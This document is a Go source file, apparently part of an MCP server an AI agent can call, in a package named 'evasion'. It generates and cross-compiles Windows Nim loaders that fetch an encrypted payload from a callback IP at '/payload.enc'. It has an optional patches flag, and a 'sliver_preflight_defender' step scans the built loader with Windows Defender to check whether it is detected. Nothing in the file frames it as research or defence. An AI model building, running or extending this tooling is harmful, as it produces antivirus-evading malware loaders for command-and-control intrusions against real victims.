@@ -1,0 +1,284 @@
+package evasion
+
+import (
+	"bytes"
+	"context"
+	"crypto/rand"
+	_ "embed"
+	"errors"
+	"fmt"
+	"io"
+	"net"
+	"net/url"
+	"os"
+	"os/exec"
+	"path/filepath"
+	"runtime"
+	"strconv"
+	"strings"
+	"time"
+)
+
+const DefenderPath = `C:\Program Files\Windows Defender\MpCmdRun.exe`
+
+// Command describes one local process invocation without a shell.
+type Command struct {
+	Name string
+	Args []string
+	Dir  string
+	Env  []string
+}
+
+// CommandResult preserves local process output separately from transport errors.
+type CommandResult struct {
+	ExitCode int
+	Stdout   string
+	Stderr   string
+}
+
+// CommandRunner permits deterministic local compiler and Defender tests.
+type CommandRunner interface {
+	Run(context.Context, Command) (CommandResult, error)
+}
+
+// ExecRunner executes commands on the MCP server host.
+type ExecRunner struct{}
+
+func (ExecRunner) Run(ctx context.Context, command Command) (CommandResult, error) {
+	process := exec.CommandContext(ctx, command.Name, command.Args...)
+	process.Dir = command.Dir
+	process.Env = append(os.Environ(), command.Env...)
+	var stdout, stderr bytes.Buffer
+	process.Stdout = &stdout
+	process.Stderr = &stderr
+	err := process.Run()
+	result := CommandResult{Stdout: stdout.String(), Stderr: stderr.String()}
+	if ctx.Err() != nil {
+		return result, ctx.Err()
+	}
+	if err == nil {
+		return result, nil
+	}
+	var exitError *exec.ExitError
+	if errors.As(err, &exitError) {
+		result.ExitCode = exitError.ExitCode()
+		return result, nil
+	}
+	return result, err
+}
+
+// Engine contains the replaceable local dependencies used by MCP handlers.
+type Engine struct {
+	Random  io.Reader
+	Loaders LoaderBuilder
+	Commands CommandRunner
+	GOOS    string
+}
+
+// DefaultEngine uses real randomness and local processes. No process runs until a tool is called.
+func DefaultEngine() *Engine {
+	runner := ExecRunner{}
+	return &Engine{Random: rand.Reader, Loaders: &Compiler{Runner: runner}, Commands: runner, GOOS: runtime.GOOS}
+}
+
+// BuildOptions controls generation and cross-compilation of both loaders.
+type BuildOptions struct {
+	CallbackIP    string
+	PayloadURL    string
+	KeysDir       string
+	OutputDir     string
+	EnablePatches bool
+}
+
+// BuildResult contains paths only after both compiler outputs are nonempty.
+type BuildResult struct {
+	RemoteLoader string
+	LocalLoader  string
+	RemoteSource string
+	LocalSource  string
+	PayloadURL   string
+	Output       string
+}
+
+// LoaderBuilder is the pipeline's typed build-stage dependency.
+type LoaderBuilder interface {
+	Build(context.Context, BuildOptions) (BuildResult, error)
+}
+
+// ErrMissingOutput distinguishes false-success compiler exits from compile failures.
+var ErrMissingOutput = errors.New("loader compiler returned success but produced a missing or empty output")
+
+// StageError identifies the exact pipeline operation that failed without parsing output text.
+type StageError struct {
+	Stage string
+	Err   error
+}
+
+func (e *StageError) Error() string { return e.Stage + ": " + e.Err.Error() }
+func (e *StageError) Unwrap() error { return e.Err }
+
+// Compiler generates real Nim sources and invokes nim with MinGW Windows settings.
+type Compiler struct {
+	Runner  CommandRunner
+	NimPath string
+}
+
+//go:embed templates/loader_common.nim.tmpl
+var loaderCommonTemplate string
+
+//go:embed templates/loader_remote.nim.tmpl
+var loaderRemoteTemplate string
+
+//go:embed templates/loader_local.nim.tmpl
+var loaderLocalTemplate string
+
+// DefaultPayloadURL keeps the reference path while correcting its inconsistent docstring.
+func DefaultPayloadURL(callbackIP string) string {
+	return (&url.URL{Scheme: "https", Host: net.JoinHostPort(callbackIP, "443"), Path: "/payload.enc"}).String()
+}
+
+func (c *Compiler) Build(ctx context.Context, options BuildOptions) (BuildResult, error) {
+	if net.ParseIP(options.CallbackIP) == nil {
+		return BuildResult{}, fmt.Errorf("callback_ip must be a valid IPv4 or IPv6 address")
+	}
+	if options.OutputDir == "" {
+		return BuildResult{}, fmt.Errorf("output directory is required")
+	}
+	if options.KeysDir == "" {
+		options.KeysDir = options.OutputDir
+	}
+	if options.PayloadURL == "" {
+		options.PayloadURL = DefaultPayloadURL(options.CallbackIP)
+	} else {
+		parsed, err := url.Parse(options.PayloadURL)
+		if err != nil || parsed.Scheme != "https" || parsed.Hostname() == "" {
+			return BuildResult{}, fmt.Errorf("payload_url must be a valid absolute HTTPS URL")
+		}
+	}
+	keysPath := filepath.Join(options.KeysDir, "crypto_keys.nim")
+	keyModule, err := os.ReadFile(keysPath)
+	if err != nil {
+		return BuildResult{}, fmt.Errorf("read crypto_keys.nim: %w", err)
+	}
+	if len(keyModule) == 0 || !bytes.Contains(keyModule, []byte("proc decryptPayload*")) {
+		return BuildResult{}, fmt.Errorf("crypto_keys.nim is empty or lacks decryptPayload")
+	}
+	if err := os.MkdirAll(options.OutputDir, 0o700); err != nil {
+		return BuildResult{}, fmt.Errorf("create loader output directory: %w", err)
+	}
+	destinationKeys := filepath.Join(options.OutputDir, "crypto_keys.nim")
+	if filepath.Clean(keysPath) != filepath.Clean(destinationKeys) {
+		if err := os.WriteFile(destinationKeys, keyModule, 0o600); err != nil {
+			return BuildResult{}, fmt.Errorf("copy crypto_keys.nim: %w", err)
+		}
+	}
+
+	remoteSource := filepath.Join(options.OutputDir, "loader_remote.nim")
+	localSource := filepath.Join(options.OutputDir, "loader_local.nim")
+	remoteLoader := filepath.Join(options.OutputDir, "loader_remote.exe")
+	localLoader := filepath.Join(options.OutputDir, "loader_local.exe")
+	common := loaderCommonTemplate
+	remote := strings.ReplaceAll(loaderRemoteTemplate, "__COMMON__", common)
+	remote = strings.ReplaceAll(remote, "__CALLBACK_IP__", strconv.Quote(options.CallbackIP))
+	remote = strings.ReplaceAll(remote, "__PAYLOAD_URL__", strconv.Quote(options.PayloadURL))
+	local := strings.ReplaceAll(loaderLocalTemplate, "__COMMON__", common)
+	if err := os.WriteFile(remoteSource, []byte(remote), 0o600); err != nil {
+		return BuildResult{}, fmt.Errorf("write remote Nim loader: %w", err)
+	}
+	if err := os.WriteFile(localSource, []byte(local), 0o600); err != nil {
+		return BuildResult{}, fmt.Errorf("write local Nim loader: %w", err)
+	}
+
+	result := BuildResult{
+		RemoteLoader: remoteLoader, LocalLoader: localLoader,
+		RemoteSource: remoteSource, LocalSource: localSource, PayloadURL: options.PayloadURL,
+	}
+	runner := c.Runner
+	if runner == nil {
+		runner = ExecRunner{}
+	}
+	nim := c.NimPath
+	if nim == "" {
+		nim = "nim"
+	}
+	outputs := make([]string, 0, 2)
+	for _, target := range []struct {
+		name   string
+		source string
+		output string
+	}{
+		{"remote", remoteSource, remoteLoader},
+		{"local", localSource, localLoader},
+	} {
+		args := []string{
+			"c", "-d:release", "-d:mingw", "--cpu:amd64", "--os:windows",
+			"--gcc.exe:x86_64-w64-mingw32-gcc", "--gcc.linkerexe:x86_64-w64-mingw32-gcc",
+			"--nimcache:" + filepath.Join(options.OutputDir, ".nimcache-"+target.name),
+			"-o:" + target.output, target.source,
+		}
+		environment := []string{}
+		if options.EnablePatches {
+			args = append(args, "-d:enablePatches")
+			environment = append(environment, "ENABLE_PATCHES=1")
+		}
+		commandResult, runErr := runner.Run(ctx, Command{Name: nim, Args: args, Dir: options.OutputDir, Env: environment})
+		if runErr != nil {
+			return BuildResult{}, fmt.Errorf("run Nim compiler for %s loader: %w", target.name, runErr)
+		}
+		combined := strings.TrimSpace(commandResult.Stdout + "\n" + commandResult.Stderr)
+		if combined != "" {
+			outputs = append(outputs, target.name+": "+combined)
+		}
+		if commandResult.ExitCode != 0 {
+			return BuildResult{}, fmt.Errorf("Nim compiler failed for %s loader (exit %d):\n%s\n%s", target.name, commandResult.ExitCode, commandResult.Stderr, commandResult.Stdout)
+		}
+		info, statErr := os.Stat(target.output)
+		if statErr != nil || info.Size() == 0 {
+			if statErr != nil {
+				return BuildResult{}, fmt.Errorf("%w: %s loader: %v", ErrMissingOutput, target.name, statErr)
+			}
+			return BuildResult{}, fmt.Errorf("%w: %s loader", ErrMissingOutput, target.name)
+		}
+	}
+	result.Output = strings.Join(outputs, "\n")
+	return result, nil
+}
+
+// DefenderResult is returned only for authoritative rc 0 and rc 2 outcomes.
+type DefenderResult struct {
+	Status   string
+	File     string
+	Detail   string
+	ExitCode int
+}
+
+// PreflightDefender scans with the server host's local MpCmdRun.exe.
+func PreflightDefender(ctx context.Context, runner CommandRunner, goos, filePath string) (DefenderResult, error) {
+	if strings.TrimSpace(filePath) == "" {
+		return DefenderResult{}, fmt.Errorf("file_path is required")
+	}
+	if goos != "windows" {
+		return DefenderResult{}, fmt.Errorf("sliver_preflight_defender requires a Windows MCP server host; current OS is %s", goos)
+	}
+	if runner == nil {
+		runner = ExecRunner{}
+	}
+	scanContext, cancel := context.WithTimeout(ctx, 120*time.Second)
+	defer cancel()
+	result, err := runner.Run(scanContext, Command{
+		Name: DefenderPath,
+		Args: []string{"-Scan", "-ScanType", "3", "-File", filePath},
+	})
+	if err != nil {
+		return DefenderResult{}, fmt.Errorf("run local Defender preflight: %w", err)
+	}
+	detail := strings.TrimSpace(strings.TrimSpace(result.Stdout) + "\n" + strings.TrimSpace(result.Stderr))
+	switch result.ExitCode {
+	case 0:
+		return DefenderResult{Status: "CLEAN", File: filePath, Detail: detail, ExitCode: 0}, nil
+	case 2:
+		return DefenderResult{Status: "DETECTED", File: filePath, Detail: detail, ExitCode: 2}, nil
+	default:
+		return DefenderResult{}, fmt.Errorf("Defender scan failed with exit code %d: %s", result.ExitCode, detail)
+	}
+}
